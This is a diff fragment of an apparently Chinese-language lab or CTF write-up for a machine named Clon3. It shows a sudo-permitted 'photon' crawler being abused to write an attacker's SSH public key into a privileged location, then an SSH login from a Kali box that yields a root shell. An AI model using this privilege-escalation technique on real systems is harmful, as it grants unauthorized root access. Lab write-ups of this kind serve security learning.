@@ -207,3 +207,25 @@ submini@Clon3:/tmp$ sudo photon -u http://127.0.0.1 -o /tmp/aaa -s 'ssh-ed25519 
 [+] Results saved in /tmp/aaa directory
 ```
 看到没有什么问题，应该写入了。
+然后在攻击机上ssh登录即可：
+```bash
+┌──(kali㉿JYlover)-[~]
+└─$ ssh -i ~/rootkey root@10.179.20.170
+The authenticity of host '10.179.20.170 (10.179.20.170)' can't be established.
+ED25519 key fingerprint is: SHA256:MjoUe5ON03T2UcSPmlU3evmpGUywqf/3IUm0+1p77cI
+This host key is known by the following other names/addresses:
+    ~/.ssh/known_hosts:3: [hashed name]
+    ~/.ssh/known_hosts:15: [hashed name]
+    ~/.ssh/known_hosts:17: [hashed name]
+    ~/.ssh/known_hosts:18: [hashed name]
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added '10.179.20.170' (ED25519) to the list of known hosts.\
+
+QQ Group:   321948805
+
+
+Last login: Sat Dec 19 07:19:04 2026 from 192.168.3.84
+root@Clon3:~# id
+uid=0(root) gid=0(root) groups=0(root)
+root@Clon3:~#
+```
